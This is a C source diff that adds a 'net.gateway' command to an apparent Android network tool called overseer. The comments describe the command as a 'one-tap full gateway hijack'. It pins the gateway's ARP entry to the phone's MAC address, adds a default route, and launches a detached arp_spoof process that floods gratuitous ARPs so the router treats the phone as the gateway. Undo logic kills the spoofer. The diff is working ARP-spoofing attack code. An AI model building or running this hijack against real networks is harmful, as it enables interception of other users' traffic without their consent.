@@ -16,6 +16,59 @@
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
+#include <signal.h>
+#include <sys/wait.h>
+#include <unistd.h>
+
+/* arp_spoof binary (the GARP/ARP-answering loop) — spawned detached by
+ * net.gateway for the full gateway hijack (router adopts phone as gw). */
+static const char *ARP_PATHS[] = {"/data/local/tmp/arp_spoof",
+                                  "/system/bin/arp_spoof", NULL};
+
+/* Read an interface MAC from sysfs. 0 ok, -1 on miss. */
+static int ovr_read_iface_mac(const char *dev, uint8_t out[6])
+{
+  char path[128];
+  snprintf(path, sizeof(path), "/sys/class/net/%s/address", dev);
+  FILE *f = fopen(path, "r");
+  if (!f)
+    return -1;
+  char line[32] = {0};
+  int ok = fgets(line, sizeof(line), f) != NULL;
+  fclose(f);
+  if (!ok)
+    return -1;
+  unsigned int v[6];
+  if (sscanf(line, "%x:%x:%x:%x:%x:%x", &v[0], &v[1], &v[2], &v[3], &v[4],
+             &v[5]) != 6)
+    return -1;
+  for (int i = 0; i < 6; i++)
+    out[i] = (uint8_t)v[i];
+  return 0;
+}
+
+/* Spawn `arp_spoof <dev> <gw_ip> -m <mac> -k 1000` detached (the GARP
+ * loop: answers WhoHas(gw) + floods broadcast GARPs so the router adopts).
+ * Returns the child PID or -1. Runs until killed (net_undo gateway.kill). */
+static pid_t ovr_spawn_arp_spoof(const char *dev, const char *gw,
+                                 const uint8_t mac[6])
+{
+  char macstr[18];
+  snprintf(macstr, sizeof(macstr), "%02x:%02x:%02x:%02x:%02x:%02x",
+           mac[0], mac[1], mac[2], mac[3], mac[4], mac[5]);
+  pid_t pid = fork();
+  if (pid < 0)
+    return -1;
+  if (pid == 0) {
+    for (int i = 0; ARP_PATHS[i]; i++) {
+      char *argv[] = {(char *)ARP_PATHS[i], (char *)dev, (char *)gw, "-m",
+                      macstr, "-k", "1000", NULL};
+      execv(ARP_PATHS[i], argv);
+    }
+    _exit(127);
+  }
+  return pid;
+}
 
 static int net_init(overseer_ctx_t *ctx) { (void)ctx; return 0; }
 static int net_shutdown(overseer_ctx_t *ctx) { (void)ctx; return 0; }
@@ -107,6 +160,14 @@ static int net_undo(overseer_ctx_t *ctx, const char *undo_cmd)
     snprintf(kind, sizeof(kind), "%s", rest + l + 1);
     rc = ovr_tc_qdisc_add_root(dev, kind);
     return rc == 0 ? 0 : -1;
+  }
+  if (strncmp(undo_cmd, "gateway.kill:", 13) == 0) {
+    pid_t pid = (pid_t)atoi(undo_cmd + 13);
+    if (pid > 0) {
+      kill(pid, SIGTERM);
+      waitpid(pid, NULL, 0);
+    }
+    return 0;
   }
   return -2;
 }
@@ -364,9 +425,72 @@ static int net_dispatch(overseer_ctx_t *ctx, const char *cmd,
     snprintf(undo, sizeof(undo), "neigh.del:%s:%s", dev, ip);
     ovr_session_add(ctx, MUT_ARP_TASK, target, "none", undo);
     snprintf(out, out_len,
-             "{\"ok\":true,\"data\":{\"dev\":\"%s\",\"ip\":\"%s\",\"mac\":"
-             "\"%s\",\"state\":\"PERMANENT\"}}",
+             "{\"ok\":true,\"data\":{\"dev\":\"%s\",\"ip\":\"%s\",\"mac\":\""
+             "%s\",\"state\":\"PERMANENT\"}}",
              dev, ip, mac);
+    return 0;
+  }
+
+  /* net.gateway {dev, gw}: one-tap full gateway hijack — neigh pin (gw ->
+   * iface MAC) + default route + spawn arp_spoof (the GARP loop so the
+   * router adopts the phone as gateway). Session-gated; undo kills the
+   * spoofer + unpins the neigh + removes the route. */
+  if (strcmp(cmd, "gateway") == 0) {
+    char gw[32] = {0};
+    if (ovr_arg_str(args_json, "dev", dev, sizeof(dev)) < 0 ||
+        !ovr_devname_valid(dev) ||
+        ovr_arg_str(args_json, "gw", gw, sizeof(gw)) < 0) {
+      snprintf(out, out_len,
+               "{\"ok\":false,\"error\":\"args: {dev, gw} (invalid)\"}");
+      return 0;
+    }
+    if (!ctx->session.active) {
+      snprintf(out, out_len,
+               "{\"ok\":false,\"error\":\"no active session\"}");
+      return 0;
+    }
+    uint8_t mac[6];
+    if (ovr_read_iface_mac(dev, mac) != 0) {
+      snprintf(out, out_len,
+               "{\"ok\":false,\"error\":\"cannot read %s MAC\"}", dev);
+      return 0;
+    }
+    char macstr[18];
+    snprintf(macstr, sizeof(macstr), "%02x:%02x:%02x:%02x:%02x:%02x",
+             mac[0], mac[1], mac[2], mac[3], mac[4], mac[5]);
+    char target[OVERSEER_TARGET_MAX];
+    char undo[OVERSEER_SNAP_MAX];
+    int rc = ovr_neigh_pin(dev, gw, macstr);
+    if (rc < 0) {
+      snprintf(out, out_len,
+               "{\"ok\":false,\"error\":\"neigh pin: rc=%d\"}", rc);
+      return 0;
+    }
+    snprintf(target, sizeof(target), "%s:neigh:%s:%s", dev, gw, macstr);
+    snprintf(undo, sizeof(undo), "neigh.del:%s:%s", dev, gw);
+    ovr_session_add(ctx, MUT_ARP_TASK, target, "none", undo);
+    /* best-effort: only record the route mutation if it actually added —
+     * wlan0 linkdown (phone on cellular) makes the default-route add fail,
+     * and a recorded-but-absent route would fail its undo. */
+    int rrc = ovr_route_add_default(dev, gw);
+    if (rrc == 0) {
+      snprintf(target, sizeof(target), "%s:route:default:via:%s", dev, gw);
+      snprintf(undo, sizeof(undo), "route.del:%s:%s", dev, gw);
+      ovr_session_add(ctx, MUT_ROUTE, target, "none", undo);
+    }
+    pid_t pid = ovr_spawn_arp_spoof(dev, gw, mac);
+    if (pid < 0) {
+      snprintf(out, out_len,
+               "{\"ok\":false,\"error\":\"arp_spoof spawn failed\"}");
+      return 0;
+    }
+    snprintf(target, sizeof(target), "%s:gateway:arp_spoof", dev);
+    snprintf(undo, sizeof(undo), "gateway.kill:%d", (int)pid);
+    ovr_session_add(ctx, MUT_ARP_TASK, target, "none", undo);
+    snprintf(out, out_len,
+             "{\"ok\":true,\"data\":{\"dev\":\"%s\",\"gw\":\"%s\",\"mac\":\"%s\","
+             "\"pid\":%d,\"spoof\":\"neigh+route+GARP\"}}",
+             dev, gw, macstr, (int)pid);
     return 0;
   }
 
